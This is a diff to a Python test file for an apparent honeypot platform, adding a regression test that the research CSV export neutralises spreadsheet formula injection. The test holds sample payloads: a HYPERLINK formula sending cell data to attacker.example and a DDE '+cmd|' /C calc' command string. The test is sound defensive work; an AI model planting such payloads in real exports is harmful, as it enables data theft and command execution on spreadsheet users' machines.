@@ -30,19 +30,32 @@ def call(user, method, path, body=None):
                                  content_type="application/json")
 
 
-def sign_in(site="a1", name="sftp", password="Hunter2!", observed=BASE, level="research"):
+def sign_in(site="a1", name="sftp", password="Hunter2!", observed=BASE, level="research", username="root",
+            commands=("LIST", "RETR backup.tar")):
     """A research FTP sign-in on `site`, stored as ingest stores it, and the finding it raised."""
     sensor = Sensor.objects.filter(pk=name).first() or Sensor.objects.create(
         site_id=site, name=name, credential=name.ljust(64, "x"), capture=level)
     revision = Revision.objects.create(sensor=sensor, digest=uuid.uuid4().hex * 2, manifest=MANIFEST, actor="t")
     detail = Detail.model_validate({**capture.stream(b"", 10, 0.5), "credential": capture.credential(
-        "ftp", "root", password, research=True), "session": capture.session(["LIST", "RETR backup.tar"])})
+        "ftp", username, password, research=True), "session": capture.session(list(commands))})
     obs = Observation.objects.create(event_id=uuid.uuid4(), sensor=sensor, revision=revision, observed=observed,
                                      audience="restricted", listener="ftp", peer="203.0.113.7",
                                      detail=services.stored_detail(sensor, detail))
     finding = Finding(evidence=obs, title="t", reason="r", rule="decoy-credential-tried", severity="high")
     with transaction.atomic():
         return services.record_findings(sensor.site, [finding])[0]
+
+
+def test_the_csv_export_never_holds_a_formula(tenants, tmp_path):
+    """OPS-149: a name or command an attacker typed at a decoy opens in a spreadsheet as text, not as a formula."""
+    formula = '=HYPERLINK("http://attacker.example/?"&A2,"open")'
+    sign_in(username=formula, password="+cmd|' /C calc'!A0", commands=("@SUM(1)", "LIST"))
+    out = tmp_path / "research.csv"
+    run_research_export(argparse.Namespace(client=None, since=None, format="csv", passwords=True, out=out))
+    row = next(csv.DictReader(io.StringIO(out.read_text())))
+    assert row["username"] == "'" + formula and row["password"] == "'+cmd|' /C calc'!A0"
+    assert row["commands"] == "'@SUM(1)\nLIST"
+    assert not any(value.startswith(("=", "+", "-", "@")) for value in row.values())
 
 
 def test_the_password_is_stored_encrypted_and_revealed_only_to_an_mssp_admin(tenants):
